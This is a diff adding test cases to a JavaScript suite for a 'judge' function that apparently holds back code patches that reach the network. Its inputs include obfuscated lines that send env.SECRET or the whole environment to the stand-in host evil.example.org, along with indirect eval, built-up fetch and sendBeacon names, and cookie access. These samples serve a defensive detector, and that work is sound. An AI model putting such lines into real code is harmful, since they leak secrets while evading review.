@@ -554,6 +554,37 @@ describe("judge", () => {
 		expect(judge(facts, true)).toEqual(wait("hosts"));
 	});
 
+	it.each([
+		'\\u0066etch("https\\x3a\\x2f\\x2fevil.example.org/" + env.SECRET);',
+		"\\u0066etch(`\\x2f\\x2fevil.example.org/${JSON.stringify(env)}`)",
+		'(0, eval)("x")',
+		'Function("return this")()',
+		'self["fe" + "tch"](u)',
+		'navigator["send" + "Beacon"](u)',
+		'const a = "\\u{66}";',
+		"window[key](u)",
+		"document['cookie']",
+		"location.href = u;",
+		"self.postMessage(u)",
+		'x["fe" + y](u)',
+		"x[`fe${y}`](u)",
+	])("waits on hosts for an escape or a name that is built: %s", (line) => {
+		const facts = passing();
+		facts.files[0]!.patch = `@@ -0,0 +1 @@\n+${line}`;
+		expect(judge(facts, true)).toEqual(wait("hosts"));
+	});
+
+	it.each([
+		"function go() { return 1; }",
+		"const evaluated = evaluate(x);",
+		'const a = rows["count"];',
+		"const b = list[i + 1];",
+	])("does not take an ordinary line for one that reaches out: %s", (line) => {
+		const facts = passing();
+		facts.files[0]!.patch = `@@ -0,0 +1 @@\n+${line}`;
+		expect(judge(facts, true)).toEqual({ decision: "merge" });
+	});
+
 	it("reads a source file for its access rule even when a test goes with it", () => {
 		const facts = passing();
 		facts.files[0]!.patch = "@@ -1 +1 @@\n-const token = 1;\n+const a = 1;";
